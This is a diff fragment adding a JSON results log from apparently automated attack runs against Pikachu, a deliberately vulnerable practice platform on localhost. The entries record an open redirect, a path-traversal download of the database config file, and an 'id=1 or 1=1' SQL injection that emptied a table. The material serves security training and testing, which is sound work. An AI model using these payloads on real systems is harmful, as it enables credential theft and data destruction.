+    "url": "http://127.0.0.1:8087/pikachu/vul/urlredirect/urlredirect.php",
+    "note": "url 参数未校验，302 到任意外部地址: http://127.0.0.1:8098/landing.html",
+    "snippet": "302"
+  },
+  {
+    "name": "不安全下载",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/unsafedownload/execdownload.php",
+    "note": "filename=../../inc/config.inc.php 下载数据库配置",
+    "snippet": ""
+  },
+  {
+    "name": "SQL注入-delete",
+    "ok": true,
+    "url": "http://127.0.0.1:8087/pikachu/vul/sqli/sqli_del.php",
+    "note": "id=1 or 1=1 清空 message 表（剩余 0 行）",
+    "snippet": "Get the pikachu Pikachu 漏洞练习平台 pika~pika~ 欢迎 骚年 try{ace.settings.loadState('main-container')}catch(e){} try{ace.settings.loadState('sidebar')}catch(e){} 系统介绍 暴力破解 概述 基于表单的暴力破解 验证码绕过(on server) 验证码绕过(on client) token防爆破? --> --> --> --> --> --> --> --> --> --> --> --> --> --> --> Cross-Site Scripting 概述 反射型xss(get) 反射型xss(post) 存储型xss DOM型xss DOM型xss-x xss之盲打 xss之过滤 xss之htmlspecialchars xss之href输出 xss之js输出 CSRF 概述 CSRF(get) CSRF(post) CSRF Token SQL-Inject 概述 数字型注入(post) 字符型注入(get) 搜索型注入 xx型注入 \"i"
+  }
+]
